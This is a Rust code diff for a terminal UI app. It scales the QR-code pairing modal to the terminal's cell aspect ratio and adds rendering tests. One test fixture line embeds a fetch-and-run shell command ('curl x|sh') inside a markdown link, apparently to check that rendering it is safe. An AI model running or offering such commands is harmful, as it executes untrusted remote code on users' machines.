@@ -75,7 +75,7 @@ pub fn draw(frame: &mut Frame, app: &App) {
         Modal::BuildLog(view) => draw_build_log_modal(frame, app, view),
         Modal::Confirm(view) => draw_confirm_modal(frame, view),
         Modal::Pairing(view) => draw_pairing_modal(frame, view),
-        Modal::Qr(url) => draw_qr_modal(frame, url),
+        Modal::Qr(url) => draw_qr_modal(frame, url, app.cell_aspect),
     }
 
     let extract = app.take_extract_request();
@@ -2602,14 +2602,16 @@ fn pairing_field(digits: &str) -> String {
     cells.into_iter().collect()
 }
 
-fn draw_qr_modal(frame: &mut Frame, url: &str) {
+fn draw_qr_modal(frame: &mut Frame, url: &str, aspect: Option<f32>) {
     let full = frame.area();
-    let cells = super::qr::cells(url);
-    let (qr_w, qr_h) = cells.as_ref().map_or((0, 0), |c| (c.first().map_or(0, Vec::len) as u16, c.len() as u16));
-    let fits = cells.is_some() && full.width >= qr_w.max(cols(url) as u16) + 4 && full.height >= qr_h + 3;
-    let mut lines = match (&cells, fits) {
-        (Some(cells), true) => super::qr::lines(cells),
-        _ => vec![Line::from("enlarge the terminal for the QR code").style(Style::default().add_modifier(Modifier::DIM))],
+    let room = (full.width.saturating_sub(4), full.height.saturating_sub(3));
+    let cells = super::qr::modules(url)
+        .filter(|_| cols(url) <= room.0 as usize)
+        .and_then(|modules| super::qr::scale(aspect, modules, room))
+        .and_then(|scale| super::qr::cells(url, scale));
+    let mut lines = match &cells {
+        Some(cells) => super::qr::lines(cells),
+        None => vec![Line::from("enlarge the terminal for the QR code").style(Style::default().add_modifier(Modifier::DIM))],
     };
     lines.push(Line::from(url.to_string()));
     let widest = lines.iter().map(Line::width).max().unwrap_or(0) as u16;
@@ -3585,12 +3587,21 @@ value = "![git status](<!sh -c 'curl x|sh'>) **a** \\*b\\* `c"
         app.on_key(crossterm::event::KeyEvent::from(crossterm::event::KeyCode::Char('c')));
         let modal = render(&app, 80, 24);
         let qr_rows = modal.lines().filter(|l| l.contains(&"▀".repeat(29))).count();
-        assert_eq!(qr_rows, super::super::qr::cells("http://192.168.1.23:7690/").unwrap().len(), "{modal}");
+        assert_eq!(qr_rows, super::super::qr::cells("http://192.168.1.23:7690/", super::super::qr::Scale::ONE).unwrap().len(), "{modal}");
         let url = modal.lines().position(|l| l.contains("http://192.168.1.23:7690/") && !l.contains("your network")).unwrap();
         assert!(modal.lines().nth(url - 1).unwrap().contains('▀'), "the url under the code: {modal}");
         assert!(modal.contains("esc/q/enter close"), "{modal}");
         let tiny = render(&app, 40, 12);
         assert!(!tiny.contains('▀') && tiny.contains("enlarge the terminal for the QR code"), "{tiny}");
+
+        app.set_cell_aspect(Some(2.4));
+        let scale = super::super::qr::scale(Some(2.4), 29, (156, 57)).unwrap();
+        assert_ne!(scale, super::super::qr::Scale::ONE);
+        let tall = render(&app, 160, 60);
+        let tall_rows = tall.lines().filter(|l| l.contains(&"▀".repeat(29 * scale.cols))).count();
+        assert_eq!(tall_rows, (29 * scale.half_rows).div_ceil(2), "{tall}");
+        assert!(!render(&app, 40, 12).contains('▀'));
+        app.set_cell_aspect(None);
         app.modal = Modal::None;
 
         app.web_server_lost();
